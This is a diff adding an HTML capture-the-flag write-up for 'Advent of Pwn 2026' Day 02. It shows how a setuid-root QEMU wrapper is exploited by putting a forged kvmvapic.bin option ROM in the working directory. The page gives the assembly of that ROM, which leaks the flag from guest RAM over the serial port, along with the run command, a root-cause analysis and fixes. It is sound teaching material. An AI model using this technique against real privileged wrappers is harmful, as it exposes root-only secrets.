@@ -1,0 +1,290 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>An Elf's Current Workbench &mdash; Advent of Pwn 2026, Day 02</title>
+<style>
+  :root{
+    --bg:#06070a;           /* near-black */
+    --panel:#0d0f14;        /* cards */
+    --panel2:#101319;       /* code */
+    --text:#e9eaee;
+    --muted:#8d94a1;
+    --hair:rgba(255,255,255,.08);
+    --red:#e5565b;          /* holly berry */
+    --green:#54c98a;        /* pine */
+    --gold:#e8c268;         /* star / north light */
+    --ice:#7fd1e6;          /* aurora */
+    --mono:"Cascadia Mono",Consolas,"SF Mono",Menlo,monospace;
+    --sans:"Segoe UI",system-ui,Roboto,Helvetica,Arial,sans-serif;
+    --serif:"Hoefler Text",Georgia,"Times New Roman",serif;
+  }
+  *{box-sizing:border-box;margin:0}
+  html{scrollbar-width:thin;scrollbar-color:rgba(132,209,230,.5) transparent}
+  body{background:var(--bg);color:var(--text);font:15px/1.65 var(--sans);
+    padding:22px 16px 48px;position:relative;overflow-x:hidden}
+  /* faint night sky + aurora wash, holiday-subtle */
+  body::before{content:"";position:fixed;inset:0;z-index:-1;
+    background:
+      radial-gradient(640px 300px at 78% -8%, rgba(84,201,138,.09), transparent 70%),
+      radial-gradient(560px 320px at 10% -4%, rgba(127,209,230,.07), transparent 70%),
+      radial-gradient(1px 1px at 20% 30%, rgba(255,255,255,.6), transparent),
+      radial-gradient(1px 1px at 70% 18%, rgba(255,255,255,.45), transparent),
+      radial-gradient(1px 1px at 42% 12%, rgba(255,255,255,.5), transparent),
+      radial-gradient(1px 1px at 88% 40%, rgba(255,255,255,.4), transparent),
+      radial-gradient(1px 1px at 33% 52%, rgba(255,255,255,.35), transparent),
+      radial-gradient(1px 1px at 60% 62%, rgba(255,255,255,.3), transparent);}
+  .frame{max-width:820px;margin:0 auto}
+
+  /* top bar */
+  .topbar{display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;row-gap:6px;
+    font:11px var(--mono);letter-spacing:2px;text-transform:uppercase;color:var(--muted);
+    padding:0 2px 12px;border-bottom:1px solid var(--hair)}
+  .topbar .flake{color:var(--ice)}
+  .topbar .solved{color:var(--green)}
+
+  /* hero */
+  .hero{padding:40px 2px 8px}
+  .kicker{font:11px var(--mono);letter-spacing:3px;text-transform:uppercase;color:var(--gold);margin-bottom:14px}
+  h1{font:600 52px/1.02 var(--serif);letter-spacing:.5px}
+  h1 .glow{color:#fff;text-shadow:0 0 22px rgba(127,209,230,.45),0 0 44px rgba(84,201,138,.2)}
+  .cane{height:4px;border-radius:4px;margin:18px 0 0;max-width:230px;
+    background:repeating-linear-gradient(45deg,var(--red) 0 9px,#f3f5f7 9px 18px)}
+  .tagline{color:var(--muted);font-style:italic;margin-top:14px}
+  .meta{display:flex;gap:22px;flex-wrap:wrap;margin-top:18px;font:12px var(--mono);color:var(--muted)}
+  .meta b{color:var(--text);font-weight:600}
+  .meta .s{color:var(--gold)}
+
+  /* cards */
+  .card{background:var(--panel);border:1px solid var(--hair);border-radius:14px;padding:18px 20px;margin-top:16px}
+  .lead b{color:var(--gold)}
+
+  /* section head */
+  .sec{display:flex;align-items:baseline;gap:12px;margin:38px 0 4px}
+  .sec .no{font:700 13px var(--mono);color:var(--red)}
+  .sec .flake{color:var(--ice);font-size:12px}
+  .sec h2{font:700 13px var(--sans);letter-spacing:2.5px;text-transform:uppercase;color:var(--text)}
+  .sec .rule{flex:1;height:1px;background:var(--hair);align-self:center}
+
+  p{margin:10px 0}
+  h3{font:700 12px var(--sans);letter-spacing:1px;text-transform:uppercase;color:var(--muted);margin:16px 0 4px}
+  ul{margin:8px 0 6px 20px}
+  li{margin:5px 0}
+  em{color:var(--text)}
+
+  /* inline + block code */
+  code{font:12.5px var(--mono);background:rgba(127,209,230,.12);color:var(--ice);border-radius:5px;padding:1px 6px}
+  pre.code{background:var(--panel2);border:1px solid var(--hair);border-radius:10px;
+    padding:14px 16px;margin:12px 0;overflow-x:auto;font:12.5px/1.6 var(--mono);color:#dfe3e9;white-space:pre}
+  pre.code code{background:none;padding:0;color:inherit}
+  pre.code .c{color:#7c8698}            /* comment */
+  pre.code .o{color:var(--gold)}        /* highlight */
+  pre.code .g{color:var(--green)}       /* flag string */
+  pre.code .r{color:var(--red)}
+  .danger{color:var(--red)}
+
+  /* table */
+  .tblwrap{overflow-x:auto;-webkit-overflow-scrolling:touch;margin-top:4px}
+  table{border-collapse:collapse;width:100%;font-size:13.5px}
+  th{text-align:left;font:600 10.5px var(--mono);letter-spacing:1.5px;text-transform:uppercase;
+    color:var(--muted);padding:10px 14px;border-bottom:1px solid var(--hair)}
+  td{padding:10px 14px;border-bottom:1px solid var(--hair);vertical-align:top}
+  tr:last-child td{border-bottom:none}
+  td:first-child{font:700 12px var(--mono);color:var(--ice);white-space:nowrap}
+
+  /* callout */
+  .callout{display:flex;gap:12px;align-items:flex-start}
+  .callout .mk{font-size:18px;line-height:1.3;flex:none}
+  .callout.good{border-color:rgba(84,201,138,.3)}
+  .callout.warn{border-color:rgba(229,86,91,.3)}
+  .callout b{color:var(--gold)}
+  .callout.warn b{color:var(--red)}
+
+  /* terminal / server reply */
+  .term{background:#04050a;border:1px solid var(--hair);border-radius:10px;padding:14px 16px;margin-top:12px;
+    font:12.5px/1.75 var(--mono);color:#cdd3dc}
+  .term .flag{color:var(--green);text-shadow:0 0 14px rgba(84,201,138,.4)}
+
+  /* footer */
+  .foot{margin-top:46px;padding-top:14px;border-top:1px solid var(--hair);
+    display:flex;justify-content:space-between;flex-wrap:wrap;row-gap:6px;
+    font:10.5px var(--mono);letter-spacing:1.5px;text-transform:uppercase;color:var(--muted)}
+  .foot .flake{color:var(--ice)}
+  .topbar a,.foot a{color:inherit;text-decoration:none;border-bottom:1px solid transparent}
+  .topbar a:hover,.foot a:hover{color:var(--ice);border-color:rgba(127,209,230,.5)}
+
+  @media (max-width:520px){
+    h1{font-size:40px}
+    .meta{gap:14px}
+    th,td{padding:9px 10px}
+    .hero{padding:30px 2px 6px}
+  }
+  @media print{
+    body::before{display:none}
+    .card,.term,pre.code{background:#fff;color:#111;border-color:#ccc}
+    body{background:#fff;color:#111}
+  }
+</style>
+</head>
+<body>
+<div class="frame">
+
+  <div class="topbar">
+    <span><span class="flake">&#10052;</span> <a href="index.html">Advent of Pwn &middot; 2026</a></span>
+    <span>Day 02 &middot; <span class="solved">Solved</span></span>
+  </div>
+
+  <div class="hero">
+    <div class="kicker">CTF Writeup</div>
+    <h1><span class="glow">An Elf's Current Workbench</span></h1>
+    <div class="cane"></div>
+    <p class="tagline">The floppy was never the problem. The machine reads from the workbench first.</p>
+    <div class="meta">
+      <span><span class="s">&#10052;</span> Class <b>qemu / setuid / firmware</b></span>
+      <span><span class="s">&#10052;</span> Date <b>2026-12-02</b></span>
+    </div>
+  </div>
+
+  <div class="card callout">
+    <span class="mk">&#127876;</span>
+    <div class="lead"><b>In one line.</b> A setuid-root wrapper boots an emulated PC with QEMU, and the
+    same command loads the real flag into guest RAM at <code>0x100000</code>. QEMU resolves its
+    firmware with <code>access(name)</code> on the <em>bare filename first</em>, which hits the current
+    working directory before the system copy. Dropping a forged option ROM named <code>kvmvapic.bin</code>
+    in a directory I control makes SeaBIOS run my code during boot; it reads the flag out of RAM and
+    prints it to the serial port. <b style="color:var(--text)">Root cause:</b> a privileged process
+    resolves firmware files by a current-directory-relative name.</div>
+  </div>
+
+  <div class="sec"><span class="no">01</span><span class="flake">&#10052;</span><h2>Recon and key files</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>The flavour text names all three parts of the bug: &ldquo;<em>access</em> some strange
+    instructions&rdquo; (the <code>access()</code> syscall), the &ldquo;<em>current</em> workbench&rdquo;
+    (the working directory), and &ldquo;strange <em>instructions</em>&rdquo; (a firmware blob).</p>
+    <div class="tblwrap"><table>
+      <thead><tr><th>File</th><th>Role</th></tr></thead>
+      <tbody>
+        <tr><td>/challenge/boot</td><td><span class="danger">setuid root</span> wrapper that launches QEMU (via <code>exec-suid</code>)</td></tr>
+        <tr><td>/challenge/boot.img</td><td>The 512-byte floppy boot sector (the &ldquo;Christmas tree&rdquo;), root-owned, opened read-only</td></tr>
+        <tr><td>/flag</td><td>Root-readable only; QEMU copies it into guest RAM</td></tr>
+      </tbody>
+    </table></div>
+    <p>The whole of <code>boot</code> (QEMU 10.2.4):</p>
+<pre class="code">#!/usr/bin/exec-suid -- /bin/bash -p
+exec /usr/bin/qemu-system-x86_64 \
+    -machine pc,accel=kvm:tcg -smp 1 -m 128M \
+    -no-user-config -nodefaults -display none -monitor none -nic none \
+    -serial stdio -no-reboot \
+    -drive file=/challenge/boot.img,if=floppy,format=raw,readonly=on \
+    <span class="o">-device loader,file=/flag,addr=0x100000,force-raw=on</span></pre>
+  </div>
+
+  <div class="sec"><span class="no">02</span><span class="flake">&#10052;</span><h2>How the flag is delivered</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>Two lines of the command matter. The generic <code>loader</code> device copies the raw bytes of
+    <code>/flag</code> into guest physical memory at <code>0x100000</code> (1&nbsp;MiB) - reading
+    <code>/flag</code> is the only reason <code>boot</code> is root. And <code>-serial stdio</code>
+    wires the guest's COM1 (<code>0x3F8</code>) to the terminal.</p>
+    <p>So the flag is already in the guest's RAM before the floppy runs. Any guest code that can read
+    <code>0x100000</code> and write COM1 leaks it. No host privilege is needed <em>inside</em> the
+    guest. The floppy itself is a dead end: root-owned and opened <code>readonly=on</code>, so it is
+    not a place to inject code.</p>
+  </div>
+
+  <div class="sec"><span class="no">03</span><span class="flake">&#10052;</span><h2>The firmware lookup hits the CWD first</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>QEMU finds its firmware and option ROMs with <code>qemu_find_file()</code>. The first thing it
+    does is try the requested name as a straight path:</p>
+<pre class="code">char *qemu_find_file(QemuFileType type, const char *name) {
+    <span class="c">/* Try the name as a straight path first */</span>
+    if (access(name, R_OK) == 0)
+        return g_strdup(name);     <span class="c">// bare name -&gt; resolves against the CWD</span>
+    <span class="c">/* ... only then search /usr/share/qemu and friends ... */</span>
+}</pre>
+    <p>The firmware names are passed bare (<code>bios-256k.bin</code>, <code>kvmvapic.bin</code>, ...),
+    so <code>access()</code> checks the current directory before the trusted one. Straceing the exact
+    command shows the two bare-name lookups that happen before the guest runs, for this configuration:</p>
+<pre class="code">access(<span class="o">"bios-256k.bin"</span>, R_OK) = -1 ENOENT   <span class="c"># main SeaBIOS image</span>
+access(<span class="o">"kvmvapic.bin"</span>,  R_OK) = -1 ENOENT   <span class="c"># vAPIC option ROM</span></pre>
+    <p>Both miss only because the directory was empty. <code>-nodefaults</code>, <code>-display none</code>
+    and <code>-nic none</code> strip the VGA and PXE ROMs, which is why just these two names appear. I
+    hijacked <code>kvmvapic.bin</code>: SeaBIOS stays intact and does all machine setup, then runs my
+    file as an option ROM during POST - no need to rebuild a whole system BIOS.</p>
+  </div>
+
+  <div class="sec"><span class="no">04</span><span class="flake">&#10052;</span><h2>The exploit: an option ROM that leaks RAM</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>A legacy option ROM is trivial to forge: signature <code>0x55 0xAA</code>, a size byte, then the
+    entry point at offset 3 where SeaBIOS far-calls during POST. My ROM enables A20, reads the flag
+    from <code>0x100000</code> (real mode <code>FFFF:0010</code>), and writes each byte to COM1,
+    polling the UART so nothing drops. It stops at the closing brace and halts, so the flag stays on
+    screen:</p>
+<pre class="code">BITS 16
+ORG 0
+    db 0x55, 0xAA        <span class="c">; option ROM signature</span>
+    db 1                 <span class="c">; size: one 512-byte block</span>
+main:                    <span class="c">; offset 3 - SeaBIOS far-calls here</span>
+    in   al, 0x92        <span class="c">; fast A20 gate</span>
+    or   al, 2
+    out  0x92, al
+    mov  ax, 0xFFFF      <span class="c">; FFFF:0010 -&gt; physical 0x100000 (the flag)</span>
+    mov  ds, ax
+    mov  si, 0x10
+    mov  cx, 128
+.dl:
+    mov  bl, [si]
+    call putc            <span class="c">; BL -&gt; COM1, polling LSR THRE</span>
+    cmp  bl, 0x7D        <span class="c">; stop after '}'</span>
+    je   .hang
+    inc  si
+    dec  cx
+    jnz  .dl
+.hang:
+    hlt
+    jmp  .hang</pre>
+    <p>Build it, pad to one block, fix the 8-bit checksum, and name the output <code>kvmvapic.bin</code>.
+    Then run the real setuid <code>boot</code> from the directory holding the forged ROM:</p>
+<pre class="code"><span class="c"># in a directory that contains the forged kvmvapic.bin</span>
+timeout 3 /challenge/boot</pre>
+    <p>QEMU's <code>access("kvmvapic.bin")</code> finds my file in the CWD, loads it as the vAPIC option
+    ROM, and SeaBIOS far-calls it during POST. Serial output:</p>
+    <div class="term">FLAG:<span class="flag">pwn.college{&hellip;}</span></div>
+  </div>
+
+  <div class="sec"><span class="no">05</span><span class="flake">&#10052;</span><h2>Root cause and fix</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>A setuid-root program ran QEMU, which resolves auxiliary files by current-directory-relative
+    names. Because <code>qemu_find_file()</code> tries <code>access(name)</code> on the bare name before
+    the system directory, an unprivileged user who controls the working directory controls which
+    firmware the privileged emulator loads - and the emulated machine runs those instructions with full
+    access to its own RAM, where the flag was already placed. This is the classic
+    current-working-directory trust bug (like <code>.</code> early in <code>PATH</code>, or a relative
+    <code>rpath</code>), pushed down into firmware resolution.</p>
+    <h3>Fix</h3>
+    <ul>
+      <li>Launch QEMU from a fixed, non-writable directory (<code>cd /</code> in the wrapper), or pass an
+      absolute <code>-L /usr/share/qemu</code> so the bare-name <code>access()</code> in the CWD never
+      matches.</li>
+      <li>Do not map a secret into the guest's address space when untrusted guest code might run; check
+      it inside the trusted floppy instead.</li>
+      <li>A setuid wrapper should normalise CWD, environment and open fds before handing control to a
+      large downstream program.</li>
+    </ul>
+  </div>
+
+  <div class="card callout warn">
+    <span class="mk">&#10054;</span>
+    <div><b>Side note.</b> The main BIOS, <code>bios-256k.bin</code>, is loaded from the CWD too and runs
+    <em>before</em> SeaBIOS, so a forged one gives total control from the reset vector. It is just more
+    work - the image has to satisfy QEMU's 256&nbsp;KiB pflash layout and set up the serial port by hand.
+    The option ROM reuses all of SeaBIOS's setup for the same result.</div>
+  </div>
+
+  <div class="foot">
+    <span><span class="flake">&#10052;</span> An Elf's Current Workbench &middot; <a href="index.html">Advent of Pwn 2026</a> &middot; Day 02</span>
+  </div>
+
+</div>
+</body>
+</html>
